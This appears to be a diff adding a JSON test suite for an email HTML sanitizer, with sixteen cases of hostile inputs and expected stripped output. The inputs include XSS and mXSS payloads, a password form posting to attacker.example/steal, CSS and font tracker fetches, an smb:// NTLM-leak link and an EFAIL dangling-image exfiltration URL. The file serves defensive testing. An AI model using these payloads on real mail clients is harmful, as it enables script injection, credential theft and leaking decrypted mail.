@@ -1,0 +1,174 @@
+{
+  "schema_version": 1,
+  "suite": "html-sanitizer",
+  "description": "Synthetic HTML/CSS email sanitization, XSS, tracking-exfiltration, and EFAIL defense cases (informed by Roundcube WashtmlTest, Delta Chat EFAIL regressions, and Graphein red-team audits).",
+  "cases": [
+    {
+      "id": "HTML-001",
+      "category": "xss",
+      "title": "Script tags and inline DOM event handlers (onload, onerror, onclick) are stripped",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<p>Hello</p><script>alert(1)</script><img src=\"cid:x\" onerror=\"alert(2)\"><a href=\"https://sender.example\" onclick=\"alert(3)\">Link</a>",
+      "expect": {
+        "must_not_contain": ["<script", "onerror", "onclick", "alert("],
+        "must_contain": ["Hello", "Link"]
+      }
+    },
+    {
+      "id": "HTML-002",
+      "category": "xss",
+      "title": "javascript:, vbscript:, and data:text/html link schemes are stripped or neutralized",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<a href=\"javascript:alert(1)\">JS</a><a href=\"vbscript:msgbox(1)\">VBS</a><a href=\"data:text/html,<script>alert(1)</script>\">DATA</a>",
+      "expect": {
+        "must_not_contain": ["javascript:", "vbscript:", "data:text/html"]
+      }
+    },
+    {
+      "id": "HTML-003",
+      "category": "hijack",
+      "title": "Base tag is stripped so attacker cannot hijack relative URLs",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<base href=\"https://attacker.example/\"><a href=\"/account\">Account</a>",
+      "expect": {
+        "must_not_contain": ["<base", "attacker.example"]
+      }
+    },
+    {
+      "id": "HTML-004",
+      "category": "redirect",
+      "title": "Meta refresh redirect tags are stripped",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<meta http-equiv=\"refresh\" content=\"0;url=https://attacker.example/phish\"><p>Body</p>",
+      "expect": {
+        "must_not_contain": ["http-equiv", "attacker.example"],
+        "must_contain": ["Body"]
+      }
+    },
+    {
+      "id": "HTML-005",
+      "category": "phishing_form",
+      "title": "Interactive credential-harvesting forms and password inputs are neutralized",
+      "source_ref": "graphein/redteam",
+      "input_html": "<form action=\"https://attacker.example/steal\" method=\"POST\"><input type=\"password\" name=\"pw\"><button>Sign in</button></form>",
+      "expect": {
+        "must_not_contain": ["<form", "attacker.example/steal", "type=\"password\""]
+      }
+    },
+    {
+      "id": "HTML-006",
+      "category": "css_exfiltration",
+      "title": "External CSS url(), @import, and background-image trackers are blocked",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<style>@import url('https://tracker.example/a.css'); body { background-image: url('https://tracker.example/bg.png'); }</style><div style=\"background:url(https://tracker.example/p.gif)\">Hi</div>",
+      "expect": {
+        "must_not_contain": ["tracker.example", "@import"],
+        "must_contain": ["Hi"]
+      }
+    },
+    {
+      "id": "HTML-007",
+      "category": "svg_xss",
+      "title": "SVG script execution, foreignObject, and external use references are stripped",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<svg onload=\"alert(1)\"><foreignObject><body onload=\"alert(2)\"></body></foreignObject><use href=\"https://attacker.example/x.svg#a\"/></svg><p>Safe</p>",
+      "expect": {
+        "must_not_contain": ["onload", "foreignObject", "attacker.example"],
+        "must_contain": ["Safe"]
+      }
+    },
+    {
+      "id": "HTML-008",
+      "category": "active_embed",
+      "title": "Iframe, object, embed, and applet active containers are stripped",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<iframe src=\"https://attacker.example/f\"></iframe><object data=\"https://attacker.example/o\"></object><embed src=\"https://attacker.example/e\"><p>Text</p>",
+      "expect": {
+        "must_not_contain": ["<iframe", "<object", "<embed", "attacker.example"],
+        "must_contain": ["Text"]
+      }
+    },
+    {
+      "id": "HTML-009",
+      "category": "ntlm_leak",
+      "title": "file://, smb://, and UNC network share URLs are blocked to prevent NTLM credential leaks",
+      "source_ref": "graphein/windows-redteam",
+      "input_html": "<img src=\"file://attacker.example/share/px.png\"><a href=\"smb://attacker.example/share\">Doc</a><a href=\"file://///attacker.example/share/a.pdf\">Share</a>",
+      "expect": {
+        "must_not_contain": ["file://", "smb://", "attacker.example"]
+      }
+    },
+    {
+      "id": "HTML-010",
+      "category": "tracking_gif",
+      "title": "Remote GIF images are blocked even when static remote images (PNG/JPEG/WebP) are allowed",
+      "source_ref": "graphein/privacy",
+      "input_html": "<img src=\"https://tracker.example/open.gif\" width=\"1\" height=\"1\"><img src=\"https://cdn.sender.example/banner.png\">",
+      "expect": {
+        "remote_gif_blocked": true
+      }
+    },
+    {
+      "id": "HTML-011",
+      "category": "css_exfiltration",
+      "title": "CSS @font-face external network fetches are stripped",
+      "source_ref": "graphein/redteam",
+      "input_html": "<style>@font-face { font-family: leak; src: url('https://tracker.example/font.woff2'); }</style><p>Hello</p>",
+      "expect": {
+        "must_not_contain": ["@font-face", "tracker.example"]
+      }
+    },
+    {
+      "id": "HTML-012",
+      "category": "mxss",
+      "title": "Unclosed style/noscript/textarea mXSS breakout payloads are neutralized cleanly",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<noscript><p title=\"</noscript><img src=x onerror=alert(1)>\"></noscript><style><!--</style><script>alert(2)</script>-->",
+      "expect": {
+        "must_not_contain": ["onerror", "<script", "alert("]
+      }
+    },
+    {
+      "id": "HTML-013",
+      "category": "efail",
+      "title": "EFAIL dangling attribute/quote exfiltration across MIME part boundaries cannot leak decrypted content",
+      "source_ref": "deltachat/efail",
+      "input_html": "<img src=\"https://attacker.example/leak?secret=",
+      "expect": {
+        "must_not_fetch_remote": true
+      }
+    },
+    {
+      "id": "HTML-014",
+      "category": "link_manifest",
+      "title": "Link sanitizer manifest captures both canonical href and visible text for click-time mismatch detection",
+      "source_ref": "graphein/phish",
+      "input_html": "<a href=\"https://click.attacker.example/go\">https://www.bank.example/signin</a>",
+      "expect": {
+        "manifest_has_href": "https://click.attacker.example/go",
+        "manifest_has_text": "https://www.bank.example/signin"
+      }
+    },
+    {
+      "id": "HTML-015",
+      "category": "link_manifest",
+      "title": "Zero-width / invisible obfuscation inside anchor text is preserved in link manifest for C2.invisible scoring",
+      "source_ref": "graphein/phish",
+      "input_html": "<a href=\"https://verify.attacker.example/login\">Sign\u200cin</a>",
+      "expect": {
+        "manifest_has_href": "https://verify.attacker.example/login",
+        "manifest_flags_invisible": true
+      }
+    },
+    {
+      "id": "HTML-016",
+      "category": "mxss",
+      "title": "MathML and template namespace-confusion XSS payloads are stripped",
+      "source_ref": "roundcube/tests/Framework/WashtmlTest.php",
+      "input_html": "<math><mtext><table><mglyph><style><!--</style><img title=\"--&gt;&lt;img src=1 onerror=alert(1)&gt;\"></table></mtext></math><template><script>alert(1)</script></template>",
+      "expect": {
+        "must_not_contain": ["<script", "onerror", "alert("]
+      }
+    }
+  ]
+}
